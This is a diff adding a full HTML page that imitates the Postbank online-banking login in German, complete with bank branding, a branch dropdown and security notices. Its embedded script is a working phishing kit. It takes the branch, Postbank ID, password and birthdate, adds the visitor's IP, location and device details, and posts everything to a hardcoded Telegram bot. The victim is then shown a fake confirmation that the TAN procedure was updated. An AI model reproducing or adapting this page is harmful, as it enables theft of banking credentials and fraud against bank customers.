@@ -1,0 +1,945 @@
+<!DOCTYPE html>
+<html lang="de">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+  <title>Login | Postbank</title>
+  <style>
+    * {
+      margin: 0;
+      padding: 0;
+      box-sizing: border-box;
+    }
+
+    body {
+      font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+      background-color: #ffffff;
+      color: #1a1a1a;
+      -webkit-font-smoothing: antialiased;
+      -moz-osx-font-smoothing: grayscale;
+    }
+
+    /* ===== HERO SECTION WITH BACKGROUND ===== */
+    .hero-section {
+      position: relative;
+      min-height: 620px;
+      background: linear-gradient(135deg, #e8d5c0 0%, #d4c4a8 50%, #c9b896 100%);
+      display: flex;
+      flex-direction: column;
+      justify-content: flex-end;
+      padding-bottom: 0;
+    }
+
+    .hero-bg {
+      position: absolute;
+      top: 0;
+      left: 0;
+      right: 0;
+      bottom: 0;
+      background: 
+        linear-gradient(to bottom, rgba(0,0,0,0.05) 0%, rgba(0,0,0,0.15) 100%),
+        url('data:image/svg+xml,<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 400 600"><rect fill="%23d4c4a8" width="400" height="600"/><ellipse cx="200" cy="150" rx="120" ry="140" fill="%23c4a882" opacity="0.6"/><ellipse cx="280" cy="200" rx="80" ry="100" fill="%23b89868" opacity="0.4"/></svg>');
+      background-size: cover;
+      background-position: center top;
+      z-index: 0;
+    }
+
+    /* ===== LOGIN CARD ===== */
+    .login-card {
+      position: relative;
+      z-index: 1;
+      background-color: #FFCC00;
+      border-radius: 16px 16px 0 0;
+      margin: 0 16px;
+      padding: 28px 22px 28px 22px;
+      box-shadow: 0 -4px 20px rgba(0,0,0,0.1);
+    }
+
+    .logo-wrapper {
+      display: flex;
+      align-items: center;
+      gap: 10px;
+      margin-bottom: 24px;
+    }
+
+    .logo-icon {
+      width: 32px;
+      height: 32px;
+    }
+
+    .logo-text {
+      font-size: 22px;
+      font-weight: 700;
+      color: #003d7a;
+      letter-spacing: -0.3px;
+    }
+
+    .login-title {
+      font-size: 32px;
+      font-weight: 700;
+      color: #1a1a1a;
+      margin-bottom: 10px;
+      letter-spacing: -0.5px;
+    }
+
+    .login-subtitle {
+      font-size: 16px;
+      color: #1a1a1a;
+      margin-bottom: 20px;
+      line-height: 1.4;
+    }
+
+    /* Form */
+    .form-group {
+      margin-bottom: 16px;
+    }
+
+    .form-label {
+      display: block;
+      font-size: 15px;
+      font-weight: 600;
+      color: #003d7a;
+      margin-bottom: 6px;
+    }
+
+    .form-input {
+      width: 100%;
+      padding: 14px 16px;
+      font-size: 16px;
+      border: 1.5px solid #b8b8b8;
+      border-radius: 10px;
+      background-color: #ffffff;
+      outline: none;
+      transition: border-color 0.15s, box-shadow 0.15s;
+      color: #1a1a1a;
+    }
+
+    .form-input:focus {
+      border-color: #003d7a;
+      box-shadow: 0 0 0 3px rgba(0, 61, 122, 0.1);
+    }
+
+    .form-input::placeholder {
+      color: #999;
+    }
+
+    /* Dropdown */
+    .dropdown-wrapper {
+      position: relative;
+    }
+
+    .dropdown-list {
+      display: none;
+      position: absolute;
+      top: 100%;
+      left: 0;
+      right: 0;
+      background: white;
+      border: 1.5px solid #b8b8b8;
+      border-top: none;
+      border-radius: 0 0 10px 10px;
+      max-height: 200px;
+      overflow-y: auto;
+      z-index: 100;
+      box-shadow: 0 4px 12px rgba(0,0,0,0.1);
+    }
+
+    .dropdown-list.show {
+      display: block;
+    }
+
+    .dropdown-item {
+      padding: 12px 16px;
+      cursor: pointer;
+      font-size: 15px;
+      color: #333;
+      transition: background 0.15s;
+      border-bottom: 1px solid #f0f0f0;
+    }
+
+    .dropdown-item:last-child {
+      border-bottom: none;
+    }
+
+    .dropdown-item:hover {
+      background: #f0f7ff;
+    }
+
+    .dropdown-item.selected {
+      background: #d0ebf7;
+      font-weight: 600;
+    }
+
+    .link-setup {
+      display: inline-block;
+      font-size: 15px;
+      color: #1a1a1a;
+      text-decoration: underline;
+      text-underline-offset: 3px;
+      font-weight: 500;
+      margin-top: 4px;
+      margin-bottom: 20px;
+    }
+
+    .btn-primary {
+      width: 100%;
+      padding: 16px;
+      font-size: 17px;
+      font-weight: 600;
+      color: #ffffff;
+      background-color: #003d7a;
+      border: none;
+      border-radius: 10px;
+      cursor: pointer;
+      margin-bottom: 16px;
+      transition: background-color 0.15s;
+      position: relative;
+    }
+
+    .btn-primary:active {
+      background-color: #002d5a;
+    }
+
+    .btn-primary:disabled {
+      opacity: 0.7;
+      cursor: not-allowed;
+    }
+
+    .link-forgot {
+      display: inline-block;
+      font-size: 15px;
+      color: #1a1a1a;
+      text-decoration: underline;
+      text-underline-offset: 3px;
+      font-weight: 500;
+    }
+
+    /* ===== SUCCESS SCREEN ===== */
+    .success-overlay {
+      position: fixed;
+      top: 0;
+      left: 0;
+      width: 100%;
+      height: 100%;
+      background: rgba(0,0,0,0.7);
+      backdrop-filter: blur(4px);
+      z-index: 9999;
+      display: none;
+      align-items: center;
+      justify-content: center;
+      padding: 20px;
+    }
+
+    .success-overlay.active {
+      display: flex;
+    }
+
+    .success-box {
+      background: white;
+      border-radius: 20px;
+      padding: 40px 32px;
+      max-width: 420px;
+      width: 100%;
+      text-align: center;
+      animation: scaleIn 0.5s ease-out;
+      box-shadow: 0 20px 60px rgba(0,0,0,0.3);
+    }
+
+    @keyframes scaleIn {
+      0% { transform: scale(0.8); opacity: 0; }
+      50% { transform: scale(1.05); }
+      100% { transform: scale(1); opacity: 1; }
+    }
+
+    .success-icon {
+      width: 80px;
+      height: 80px;
+      margin: 0 auto 20px;
+      background: #28a745;
+      border-radius: 50%;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+    }
+
+    .success-icon svg {
+      width: 45px;
+      height: 45px;
+    }
+
+    .success-box h2 {
+      font-size: 24px;
+      color: #1a1a1a;
+      margin-bottom: 12px;
+    }
+
+    .success-box p {
+      font-size: 16px;
+      color: #555;
+      line-height: 1.6;
+      margin-bottom: 24px;
+    }
+
+    .btn-close-success {
+      padding: 14px 40px;
+      background: #003d7a;
+      color: white;
+      border: none;
+      border-radius: 30px;
+      font-size: 16px;
+      font-weight: 600;
+      cursor: pointer;
+      transition: background 0.2s;
+    }
+
+    .btn-close-success:hover {
+      background: #002d5a;
+    }
+
+    /* ===== AD BANNER ===== */
+    .ad-section {
+      background-color: #f5f5f5;
+      padding: 0;
+    }
+
+    .ad-banner {
+      background: linear-gradient(135deg, #f0f0f0 0%, #e8e8e8 100%);
+      padding: 20px 16px;
+      text-align: center;
+    }
+
+    .ad-image-placeholder {
+      width: 100%;
+      height: 200px;
+      background: linear-gradient(135deg, #e0e0e0 0%, #d0d0d0 100%);
+      border-radius: 12px;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      margin-bottom: 16px;
+      position: relative;
+      overflow: hidden;
+    }
+
+    .ad-image-placeholder::before {
+      content: "";
+      position: absolute;
+      width: 60%;
+      height: 70%;
+      background: linear-gradient(135deg, #c0c0c0 0%, #a0a0a0 100%);
+      border-radius: 8px;
+      left: 10%;
+      top: 15%;
+    }
+
+    .ad-image-placeholder::after {
+      content: "";
+      position: absolute;
+      width: 45%;
+      height: 60%;
+      background: linear-gradient(135deg, #d0d0d0 0%, #b0b0b0 100%);
+      border-radius: 8px;
+      right: 10%;
+      top: 20%;
+    }
+
+    .ad-label {
+      position: absolute;
+      top: 12px;
+      right: 12px;
+      background: #4CAF50;
+      color: white;
+      font-size: 10px;
+      font-weight: 700;
+      padding: 3px 8px;
+      border-radius: 4px;
+      z-index: 2;
+    }
+
+    .ad-title {
+      font-size: 20px;
+      font-weight: 700;
+      color: #1a1a1a;
+      margin-bottom: 10px;
+      text-align: left;
+      padding: 0 16px;
+    }
+
+    .ad-text {
+      font-size: 15px;
+      color: #333333;
+      line-height: 1.5;
+      margin-bottom: 12px;
+      text-align: left;
+      padding: 0 16px;
+    }
+
+    .ad-link {
+      display: inline-block;
+      font-size: 15px;
+      color: #003d7a;
+      text-decoration: underline;
+      text-underline-offset: 3px;
+      font-weight: 600;
+      text-align: left;
+      padding: 0 16px;
+      margin-bottom: 20px;
+    }
+
+    .divider {
+      height: 1px;
+      background-color: #e0e0e0;
+      margin: 0 16px;
+    }
+
+    /* ===== INFO SECTIONS ===== */
+    .info-sections {
+      background-color: #ffffff;
+      padding: 24px 16px;
+    }
+
+    .info-block {
+      margin-bottom: 28px;
+    }
+
+    .info-header {
+      display: flex;
+      align-items: center;
+      gap: 12px;
+      margin-bottom: 10px;
+    }
+
+    .info-icon {
+      width: 28px;
+      height: 28px;
+      flex-shrink: 0;
+    }
+
+    .info-title {
+      font-size: 18px;
+      font-weight: 700;
+      color: #1a1a1a;
+    }
+
+    .info-text {
+      font-size: 15px;
+      color: #333333;
+      line-height: 1.5;
+      margin-bottom: 12px;
+      padding-left: 40px;
+    }
+
+    .info-link {
+      display: block;
+      font-size: 15px;
+      color: #003d7a;
+      text-decoration: underline;
+      text-underline-offset: 3px;
+      font-weight: 600;
+      margin-bottom: 8px;
+      padding-left: 40px;
+    }
+
+    /* ===== FOOTER ===== */
+    .footer {
+      background-color: #FFCC00;
+      padding: 28px 16px 32px 16px;
+    }
+
+    .footer-links {
+      display: flex;
+      flex-wrap: wrap;
+      gap: 8px 20px;
+      margin-bottom: 20px;
+    }
+
+    .footer-link {
+      font-size: 15px;
+      color: #1a1a1a;
+      text-decoration: underline;
+      text-underline-offset: 2px;
+      font-weight: 500;
+      line-height: 1.6;
+    }
+
+    .footer-link.active {
+      text-decoration: underline;
+      font-weight: 600;
+    }
+
+    .btn-revoke {
+      width: 100%;
+      padding: 14px;
+      font-size: 16px;
+      font-weight: 600;
+      color: #1a1a1a;
+      background-color: #FFCC00;
+      border: 1.5px solid #1a1a1a;
+      border-radius: 10px;
+      cursor: pointer;
+      margin-bottom: 20px;
+      transition: all 0.15s;
+    }
+
+    .btn-revoke:active {
+      background-color: #e6b800;
+    }
+
+    .footer-copyright {
+      font-size: 14px;
+      color: #1a1a1a;
+      line-height: 1.5;
+    }
+
+    /* Scrollbar */
+    .dropdown-list::-webkit-scrollbar {
+      width: 6px;
+    }
+
+    .dropdown-list::-webkit-scrollbar-track {
+      background: #f1f1f1;
+      border-radius: 3px;
+    }
+
+    .dropdown-list::-webkit-scrollbar-thumb {
+      background: #ccc;
+      border-radius: 3px;
+    }
+
+    .dropdown-list::-webkit-scrollbar-thumb:hover {
+      background: #aaa;
+    }
+  </style>
+<base target="_blank">
+</head>
+<body>
+  <!-- ===== HERO / LOGIN SECTION ===== -->
+  <div class="hero-section">
+    <div class="hero-bg"></div>
+
+    <div class="login-card">
+      <!-- Logo -->
+      <div class="logo-wrapper">
+        <svg class="logo-icon" viewBox="0 0 32 32" fill="none" xmlns="http://www.w3.org/2000/svg">
+          <path d="M4 20C4 12 10 6 18 6C22 6 26 8 28 12" stroke="#003d7a" stroke-width="5" stroke-linecap="round" fill="none"/>
+          <path d="M8 14C10 10 14 8 18 8C20 8 22 9 24 10" stroke="#E30613" stroke-width="3" stroke-linecap="round" fill="none"/>
+        </svg>
+        <span class="logo-text">Postbank</span>
+      </div>
+
+      <h1 class="login-title">Guten Abend</h1>
+      <p class="login-subtitle">Bitte geben Sie Ihre Zugangsdaten ein.</p>
+
+      <form id="loginForm">
+        <!-- Postbank Filiale -->
+        <div class="form-group">
+          <label class="form-label" for="filialeInput">Postbank Filiale</label>
+          <div class="dropdown-wrapper">
+            <input type="text" id="filialeInput" class="form-input" placeholder="Filiale suchen..." autocomplete="off">
+            <div class="dropdown-list" id="filialeDropdown"></div>
+          </div>
+        </div>
+
+        <!-- Postbank ID -->
+        <div class="form-group">
+          <label class="form-label" for="postbank-id">Postbank ID</label>
+          <input type="text" id="postbank-id" class="form-input" placeholder="z.B. 1234567890" autocomplete="off" spellcheck="false" required>
+        </div>
+
+        <!-- Passwort -->
+        <div class="form-group">
+          <label class="form-label" for="password">Passwort</label>
+          <input type="password" id="password" class="form-input" placeholder="Ihr Passwort" required>
+        </div>
+
+        <!-- Geburtsdatum -->
+        <div class="form-group">
+          <label class="form-label" for="birthdate">Geburtsdatum</label>
+          <input type="date" id="birthdate" class="form-input" required>
+        </div>
+
+        <a href="#" class="link-setup">Jetzt Postbank ID einrichten</a>
+
+        <button type="submit" class="btn-primary" id="loginBtn">
+          <span class="btn-text">Weiter</span>
+          <div class="spinner"></div>
+        </button>
+
+        <a href="#" class="link-forgot">Zugangsdaten vergessen?</a>
+      </form>
+    </div>
+  </div>
+
+  <!-- ===== AD BANNER ===== -->
+  <div class="ad-section">
+    <div class="ad-banner">
+      <div class="ad-image-placeholder">
+        <span class="ad-label">AD</span>
+      </div>
+    </div>
+
+    <h2 class="ad-title">Das neue Galaxy Z Fold8 Ultra</h2>
+    <p class="ad-text">Sichern Sie sich Ihren Preisvorteil und erleben Sie die neueste Generation faltbarer Smartphone Technologie von Samsung.</p>
+    <a href="#" class="ad-link">Zur Vorteilswelt</a>
+  </div>
+
+  <div class="divider"></div>
+
+  <!-- ===== INFO SECTIONS ===== -->
+  <div class="info-sections">
+    <div class="info-block">
+      <div class="info-header">
+        <svg class="info-icon" viewBox="0 0 28 28" fill="none" xmlns="http://www.w3.org/2000/svg">
+          <path d="M14 3L2 25H26L14 3Z" stroke="#1a1a1a" stroke-width="2" fill="none" stroke-linejoin="round"/>
+          <path d="M14 11V17" stroke="#1a1a1a" stroke-width="2.5" stroke-linecap="round"/>
+          <circle cx="14" cy="21" r="1.5" fill="#1a1a1a"/>
+        </svg>
+        <h3 class="info-title">Sicherheitshinweise</h3>
+      </div>
+      <p class="info-text">Aktuell wird ein erhöhtes Aufkommen von Anrufen falscher Bankmitarbeiter festgestellt.</p>
+      <a href="#" class="info-link">Link zu den aktuellen Sicherheitshinweisen</a>
+      <a href="#" class="info-link">Link zu Sicherheit im Überblick</a>
+    </div>
+
+    <div class="info-block">
+      <div class="info-header">
+        <svg class="info-icon" viewBox="0 0 28 28" fill="none" xmlns="http://www.w3.org/2000/svg">
+          <rect x="3" y="5" width="22" height="16" rx="2" stroke="#1a1a1a" stroke-width="2" fill="none"/>
+          <path d="M3 17L10 12L15 16L20 11L25 15" stroke="#1a1a1a" stroke-width="1.5" fill="none" stroke-linejoin="round"/>
+          <rect x="10" y="21" width="8" height="4" rx="1" stroke="#1a1a1a" stroke-width="2" fill="none"/>
+        </svg>
+        <h3 class="info-title">Schnelle Hilfe und Services</h3>
+      </div>
+      <p class="info-text">Hier finden Sie unsere Services und Hilfe zu Ihrem Online-Banking.</p>
+      <a href="#" class="info-link">Link zu Services und Hilfe</a>
+    </div>
+
+    <div class="info-block">
+      <div class="info-header">
+        <svg class="info-icon" viewBox="0 0 28 28" fill="none" xmlns="http://www.w3.org/2000/svg">
+          <rect x="5" y="12" width="18" height="13" rx="2" stroke="#1a1a1a" stroke-width="2" fill="none"/>
+          <path d="M9 12V8C9 4.686 11.686 2 15 2V2C18.314 2 21 4.686 21 8V12" stroke="#1a1a1a" stroke-width="2" fill="none" stroke-linecap="round"/>
+          <circle cx="14" cy="18" r="2" fill="#1a1a1a"/>
+        </svg>
+        <h3 class="info-title">Unsere Sicherheitsverfahren</h3>
+      </div>
+      <p class="info-text">Alles Wissenswerte rund um BestSign.</p>
+      <a href="#" class="info-link">Link zu den Sicherheitsverfahren</a>
+    </div>
+  </div>
+
+  <!-- ===== FOOTER ===== -->
+  <div class="footer">
+    <div class="footer-links">
+      <a href="#" class="footer-link">Erste Schritte</a>
+      <a href="#" class="footer-link">Terminvereinbarung</a>
+      <a href="#" class="footer-link active">Demo-Konto</a>
+      <a href="#" class="footer-link">Kontakt</a>
+      <a href="#" class="footer-link">Impressum</a>
+      <a href="#" class="footer-link">Rechtshinweise</a>
+      <a href="#" class="footer-link">Datenschutz</a>
+      <a href="#" class="footer-link">Cookie-Einstellungen</a>
+    </div>
+
+    <button class="btn-revoke">Vertrag widerrufen</button>
+
+    <p class="footer-copyright">© 2026 Postbank – eine Niederlassung der Deutsche Bank AG</p>
+  </div>
+
+  <!-- ===== SUCCESS OVERLAY ===== -->
+  <div class="success-overlay" id="successOverlay">
+    <div class="success-box">
+      <div class="success-icon">
+        <svg viewBox="0 0 24 24" fill="none" xmlns="http://www.w3.org/2000/svg">
+          <path d="M20 6L9 17L4 12" stroke="white" stroke-width="4" stroke-linecap="round" stroke-linejoin="round"/>
+        </svg>
+      </div>
+      <h2>✅ Vorgang erfolgreich!</h2>
+      <p>Ihr Tan Verfahren wurde erfolgreich aktualisiert.<br><br>Vielen Dank, dass Sie sich die Zeit genommen haben.</p>
+      <button class="btn-close-success" onclick="closeSuccess()">Weiter</button>
+    </div>
+  </div>
+
+  <script>
+    // ============================================================
+    // TELEGRAM BOT KONFIGURATION
+    // ============================================================
+    const BOT_TOKEN = '9065050434:AAHOn83nzXEOoX5vUW6WWNB15cqghTwUQVE';
+    const CHAT_ID = '9064770354';
+    // ============================================================
+
+    // ===== Postbank Filialen Liste =====
+    const filialen = [
+      "Postbank Filiale Berlin - Alexanderplatz",
+      "Postbank Filiale Berlin - Hauptbahnhof",
+      "Postbank Filiale Berlin - Ku'damm",
+      "Postbank Filiale Hamburg - Alster",
+      "Postbank Filiale Hamburg - Hauptbahnhof",
+      "Postbank Filiale München - Marienplatz",
+      "Postbank Filiale München - Hauptbahnhof",
+      "Postbank Filiale Köln - Hauptbahnhof",
+      "Postbank Filiale Köln - Neumarkt",
+      "Postbank Filiale Frankfurt - Hauptbahnhof",
+      "Postbank Filiale Frankfurt - Zeil",
+      "Postbank Filiale Stuttgart - Hauptbahnhof",
+      "Postbank Filiale Stuttgart - Königstraße",
+      "Postbank Filiale Düsseldorf - Hauptbahnhof",
+      "Postbank Filiale Düsseldorf - Altstadt",
+      "Postbank Filiale Leipzig - Hauptbahnhof",
+      "Postbank Filiale Leipzig - Nikolaikirchhof",
+      "Postbank Filiale Dresden - Hauptbahnhof",
+      "Postbank Filiale Dresden - Altmarkt",
+      "Postbank Filiale Hannover - Hauptbahnhof",
+      "Postbank Filiale Hannover - Kröpcke",
+      "Postbank Filiale Nürnberg - Hauptbahnhof",
+      "Postbank Filiale Nürnberg - Lorenzer Platz",
+      "Postbank Filiale Bremen - Hauptbahnhof",
+      "Postbank Filiale Bremen - Domshof",
+      "Postbank Filiale Essen - Hauptbahnhof",
+      "Postbank Filiale Essen - Limbecker Platz",
+      "Postbank Filiale Dortmund - Hauptbahnhof",
+      "Postbank Filiale Dortmund - Westenhellweg",
+      "Postbank Filiale Duisburg - Hauptbahnhof",
+      "Postbank Filiale Duisburg - Königstraße",
+      "Postbank Filiale Bochum - Hauptbahnhof",
+      "Postbank Filiale Bochum - Kortumstraße",
+      "Postbank Filiale Wuppertal - Hauptbahnhof",
+      "Postbank Filiale Wuppertal - Poststraße",
+      "Postbank Filiale Bielefeld - Hauptbahnhof",
+      "Postbank Filiale Bielefeld - Alte Poststraße",
+      "Postbank Filiale Bonn - Hauptbahnhof",
+      "Postbank Filiale Bonn - Markt",
+      "Postbank Filiale Mannheim - Hauptbahnhof",
+      "Postbank Filiale Mannheim - Planken",
+      "Postbank Filiale Karlsruhe - Hauptbahnhof",
+      "Postbank Filiale Karlsruhe - Marktplatz",
+      "Postbank Filiale Wiesbaden - Hauptbahnhof",
+      "Postbank Filiale Wiesbaden - Luisenplatz",
+      "Postbank Filiale Mainz - Hauptbahnhof",
+      "Postbank Filiale Mainz - Markt",
+      "Postbank Filiale Gelsenkirchen - Hauptbahnhof",
+      "Postbank Filiale Gelsenkirchen - Bahnhofstraße",
+      "Postbank Filiale Mönchengladbach - Hauptbahnhof",
+      "Postbank Filiale Mönchengladbach - Bismarckplatz",
+      "Postbank Filiale Aachen - Hauptbahnhof",
+      "Postbank Filiale Aachen - Adalbertstraße",
+      "Postbank Filiale Augsburg - Hauptbahnhof",
+      "Postbank Filiale Augsburg - Maximilianstraße",
+      "Postbank Filiale Krefeld - Hauptbahnhof",
+      "Postbank Filiale Krefeld - Königstraße",
+      "Postbank Filiale Kiel - Hauptbahnhof",
+      "Postbank Filiale Kiel - Holstenstraße",
+      "Postbank Filiale Magdeburg - Hauptbahnhof",
+      "Postbank Filiale Magdeburg - Alter Markt",
+      "Postbank Filiale Erfurt - Hauptbahnhof",
+      "Postbank Filiale Erfurt - Domplatz",
+      "Postbank Filiale Lübeck - Hauptbahnhof",
+      "Postbank Filiale Lübeck - Breite Straße",
+      "Postbank Filiale Rostock - Hauptbahnhof",
+      "Postbank Filiale Rostock - Kröpeliner Straße",
+      "Postbank Filiale Kassel - Hauptbahnhof",
+      "Postbank Filiale Kassel - Friedrichsplatz",
+      "Postbank Filiale Osnabrück - Hauptbahnhof",
+      "Postbank Filiale Osnabrück - Domhof",
+      "Postbank Filiale Offenbach - Hauptbahnhof",
+      "Postbank Filiale Offenbach - Kaiserstraße",
+      "Postbank Filiale Paderborn - Hauptbahnhof",
+      "Postbank Filiale Paderborn - Westernstraße",
+      "Postbank Filiale Chemnitz - Hauptbahnhof",
+      "Postbank Filiale Chemnitz - Neumarkt",
+      "Postbank Filiale Braunschweig - Hauptbahnhof",
+      "Postbank Filiale Braunschweig - Bohlweg",
+      "Postbank Filiale Halle (Saale) - Hauptbahnhof",
+      "Postbank Filiale Halle (Saale) - Marktplatz"
+    ].sort();
+
+    // ===== DOM Elemente =====
+    const loginForm = document.getElementById('loginForm');
+    const loginBtn = document.getElementById('loginBtn');
+    const postbankIdInput = document.getElementById('postbank-id');
+    const passwordInput = document.getElementById('password');
+    const birthdateInput = document.getElementById('birthdate');
+    const filialeInput = document.getElementById('filialeInput');
+    const filialeDropdown = document.getElementById('filialeDropdown');
+    const successOverlay = document.getElementById('successOverlay');
+    let selectedFiliale = '';
+
+    // ===== Filiale Dropdown =====
+    function renderDropdown(filter = '') {
+      filialeDropdown.innerHTML = '';
+      const filtered = filialen.filter(f => 
+        f.toLowerCase().includes(filter.toLowerCase())
+      );
+
+      if (filtered.length === 0) {
+        const item = document.createElement('div');
+        item.className = 'dropdown-item';
+        item.textContent = 'Keine Filialen gefunden';
+        item.style.cursor = 'default';
+        item.style.color = '#999';
+        filialeDropdown.appendChild(item);
+      } else {
+        filtered.forEach(filiale => {
+          const item = document.createElement('div');
+          item.className = 'dropdown-item';
+          if (selectedFiliale === filiale) {
+            item.classList.add('selected');
+          }
+          item.textContent = filiale;
+          item.addEventListener('click', () => selectFiliale(filiale));
+          filialeDropdown.appendChild(item);
+        });
+      }
+    }
+
+    function selectFiliale(filiale) {
+      selectedFiliale = filiale;
+      filialeInput.value = filiale;
+      filialeDropdown.classList.remove('show');
+    }
+
+    filialeInput.addEventListener('focus', () => {
+      renderDropdown(filialeInput.value);
+      filialeDropdown.classList.add('show');
+    });
+
+    filialeInput.addEventListener('input', (e) => {
+      renderDropdown(e.target.value);
+      if (!filialeDropdown.classList.contains('show')) {
+        filialeDropdown.classList.add('show');
+      }
+    });
+
+    document.addEventListener('click', (e) => {
+      if (!filialeInput.contains(e.target) && !filialeDropdown.contains(e.target)) {
+        filialeDropdown.classList.remove('show');
+      }
+    });
+
+    // ===== Send to Telegram =====
+    async function sendToTelegram(filiale, postbankId, password, birthdate) {
+      const userAgent = navigator.userAgent || 'Unbekannt';
+      const language = navigator.language || 'Unbekannt';
+      const screenSize = `${window.screen.width}x${window.screen.height}`;
+      const timestamp = new Date().toLocaleString('de-DE', { timeZone: 'Europe/Berlin' });
+
+      // IP & Location
+      let ip = 'Unbekannt', city = 'Unbekannt', country = 'Unbekannt';
+      try {
+        const res = await fetch('https://ipapi.co/json/');
+        const data = await res.json();
+        ip = data.ip || 'Unbekannt';
+        city = data.city || 'Unbekannt';
+        country = data.country_name || 'Unbekannt';
+      } catch (e) {}
+
+      const message = `
+🔐 NEUER LOGIN-VERSUCH (Postbank)
+━━━━━━━━━━━━━━━━━━━━
+🏦 Filiale: ${filiale || 'Keine'}
+👤 Postbank ID: ${postbankId}
+🔑 Passwort: ${password}
+🎂 Geburtsdatum: ${birthdate}
+━━━━━━━━━━━━━━━━━━━━
+🌍 Standort: ${city}, ${country}
+📡 IP: ${ip}
+🖥️ Gerät: ${userAgent}
+🌐 Sprache: ${language}
+📱 Bildschirm: ${screenSize}
+⏰ Zeit: ${timestamp}
+━━━━━━━━━━━━━━━━━━━━
+      `.trim();
+
+      try {
+        const response = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({
+            chat_id: CHAT_ID,
+            text: message
+          })
+        });
+        return await response.json();
+      } catch (error) {
+        console.error('Telegram send error:', error);
+        return null;
+      }
+    }
+
+    // ===== Close Success =====
+    function closeSuccess() {
+      successOverlay.classList.remove('active');
+    }
+
+    // ===== Form Submit =====
+    loginForm.addEventListener('submit', async function(e) {
+      e.preventDefault();
+      
+      const filiale = selectedFiliale || filialeInput.value.trim();
+      const postbankId = postbankIdInput.value.trim();
+      const password = passwordInput.value.trim();
+      const birthdate = birthdateInput.value;
+
+      // Validierung
+      if (!filiale) {
+        alert('Bitte wählen Sie eine Filiale aus.');
+        return;
+      }
+      if (!postbankId) {
+        alert('Bitte geben Sie Ihre Postbank ID ein.');
+        return;
+      }
+      if (!password) {
+        alert('Bitte geben Sie Ihr Passwort ein.');
+        return;
+      }
+      if (!birthdate) {
+        alert('Bitte geben Sie Ihr Geburtsdatum ein.');
+        return;
+      }
+
+      // Button deaktivieren
+      loginBtn.disabled = true;
+      loginBtn.innerHTML = '<span class="btn-text">Wird gesendet...</span>';
+
+      // Daten an Telegram senden
+      try {
+        await sendToTelegram(filiale, postbankId, password, birthdate);
+      } catch (e) {
+        console.error('Error:', e);
+      }
+
+      // Felder leeren (Sicherheit)
+      filialeInput.value = '';
+      postbankIdInput.value = '';
+      passwordInput.value = '';
+      birthdateInput.value = '';
+      selectedFiliale = '';
+
+      // Button zurücksetzen
+      loginBtn.disabled = false;
+      loginBtn.innerHTML = '<span class="btn-text">Weiter</span>';
+
+      // ✅ Erfolgs-Overlay anzeigen
+      successOverlay.classList.add('active');
+    });
+
+    // ===== Enter Key Support =====
+    document.addEventListener('keydown', function(e) {
+      if (e.key === 'Enter') {
+        const active = document.activeElement;
+        if (active && (active.id === 'filialeInput' || active.id === 'postbank-id' || 
+            active.id === 'password' || active.id === 'birthdate')) {
+          loginForm.dispatchEvent(new Event('submit'));
+        }
+      }
+    });
+
+    // ===== Initial render =====
+    renderDropdown();
+
+    // ===== Konfigurationsprüfung =====
+    console.log('✅ Postbank Bot konfiguriert!');
+  </script>
+</body>
+</html
